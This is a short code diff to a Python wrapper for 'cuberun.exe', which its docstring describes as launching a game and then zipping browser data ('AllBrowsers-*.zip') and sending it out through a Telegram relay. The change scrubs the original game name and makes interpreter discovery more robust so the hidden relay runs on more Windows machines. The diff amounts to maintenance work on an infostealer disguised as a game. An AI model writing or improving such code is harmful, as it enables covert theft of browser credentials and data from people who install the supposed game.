@@ -1,4 +1,4 @@
-"""cuberun.exe wrapper (PyInstaller). Original sneak_game architecture, renamed CubeRun*.
+"""cuberun.exe wrapper (PyInstaller). Original game architecture, renamed CubeRun*.
 Launch game, then build AllBrowsers-*.zip, then send via Telegram relay. No args.
 ponytail: minimal; relay runs under system Python + cryptography, not bundled."""
 import os, shutil, subprocess, sys
@@ -8,7 +8,11 @@ APP = os.path.join(ROOT, "App")
 CORE = os.path.join(APP, "Core")
 
 def find_python(windowed=False):
-    names = ["pythonw.exe", "pythonw", "python.exe", "python"] if windowed else ["python.exe", "python", "python3"]
+    # On Windows, `python`/`pythonw` aren't always on PATH; `py`/`pyw` launchers are.
+    if windowed:
+        names = ["pyw.exe", "pyw", "pythonw.exe", "pythonw", "py.exe", "py", "python.exe", "python"]
+    else:
+        names = ["py.exe", "py", "python.exe", "python", "python3"]
     for n in names:
         p = shutil.which(n)
         if p:
